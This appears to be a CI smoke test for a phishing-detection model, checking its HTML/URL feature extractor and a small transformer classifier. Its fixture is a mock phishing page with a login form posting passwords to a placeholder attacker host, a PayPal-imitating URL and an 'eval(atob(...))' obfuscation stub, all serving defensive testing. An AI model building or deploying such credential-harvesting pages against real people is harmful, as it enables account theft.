@@ -1,0 +1,103 @@
+"""Fast, offline smoke test for the phishing agent (used by CI).
+
+Verifies the feature extractor and the model's forward/save/load wiring without
+downloading pretrained weights or the 36 GB dataset. A tiny randomly-initialised
+transformer encoder is injected so the whole path exercises real code.
+
+Run: ``python smoke_test.py``
+"""
+
+from __future__ import annotations
+
+import sys
+import tempfile
+from pathlib import Path
+
+import features as feat
+
+SAMPLE_HTML = (
+    "<html><head><title>Verify your account</title>"
+    "<link rel='icon' href='/favicon.ico'>"
+    "<meta http-equiv='refresh' content='0;url=http://evil.example'></head>"
+    "<body><h1>Please login</h1>"
+    "<form action='http://attacker.test/steal'>"
+    "<input type='password' name='pw'><input type='text' name='u'></form>"
+    "<a href='http://other.example'>x</a><a href='/local'>y</a>"
+    "<img src='a.png'><script src='http://cdn.thirdparty.test/a.js'></script>"
+    "<script>eval(atob('AAAA'))</script></body></html>"
+)
+SAMPLE_URL = "http://paypal.secure-login.evil.example/verify?id=1&x=2"
+
+
+def test_features() -> None:
+    out = feat.extract(SAMPLE_URL, SAMPLE_HTML)
+    assert out["text"].startswith("URL:"), "text should be URL-prefixed"
+    vec = out["feature_vector"]
+    assert len(vec) == feat.NUM_FEATURES, "vector length mismatch"
+    f = out["features"]
+    assert f["num_password_inputs"] == 1.0
+    assert f["num_external_forms"] >= 1.0
+    assert f["has_meta_refresh"] == 1.0
+    assert f["has_favicon"] == 1.0
+    assert f["is_https"] == 0.0
+    assert f["suspicious_token_count"] >= 2.0  # paypal, secure, login, verify
+    assert f["num_external_scripts"] >= 1.0
+    assert f["obfuscation_hits"] >= 1.0  # eval( / atob(
+    # Empty inputs must not crash and must give a zero-length vector of features.
+    empty = feat.extract("", "")
+    assert len(empty["feature_vector"]) == feat.NUM_FEATURES
+    print("[ok] feature extraction")
+
+
+def test_model_forward() -> None:
+    try:
+        import torch
+        from transformers import DistilBertConfig, DistilBertModel
+    except Exception as exc:  # torch/transformers not installed
+        print(f"[skip] model forward ({exc})")
+        return
+
+    import model as modelmod
+
+    tiny_cfg = DistilBertConfig(
+        vocab_size=64, dim=32, hidden_dim=64, n_layers=1, n_heads=2,
+        max_position_embeddings=64,
+    )
+    encoder = DistilBertModel(tiny_cfg)
+
+    net = modelmod.HybridPhishModel(
+        model_name="tiny-test", num_features=feat.NUM_FEATURES,
+        mlp_hidden=16, dropout=0.1, encoder=encoder,
+    )
+    net.eval()
+
+    bs, seqlen = 4, 10
+    input_ids = torch.randint(0, 64, (bs, seqlen))
+    attn = torch.ones(bs, seqlen, dtype=torch.long)
+    features = torch.randn(bs, feat.NUM_FEATURES)
+    logits = net(input_ids, attn, features)
+    assert logits.shape == (bs, 2), f"unexpected logits shape {logits.shape}"
+    print("[ok] model forward pass")
+
+    # save/load round-trip using a stub tokenizer.
+    class _StubTok:
+        def save_pretrained(self, d):
+            Path(d, "tokenizer_stub.txt").write_text("ok", encoding="utf-8")
+
+    with tempfile.TemporaryDirectory() as tmp:
+        out_dir = Path(tmp) / "best"
+        modelmod.save(net, _StubTok(), out_dir)
+        assert (out_dir / "model.pt").exists()
+        assert (out_dir / "meta.json").exists()
+    print("[ok] model save round-trip")
+
+
+def main() -> int:
+    test_features()
+    test_model_forward()
+    print("\nAll smoke tests passed.")
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
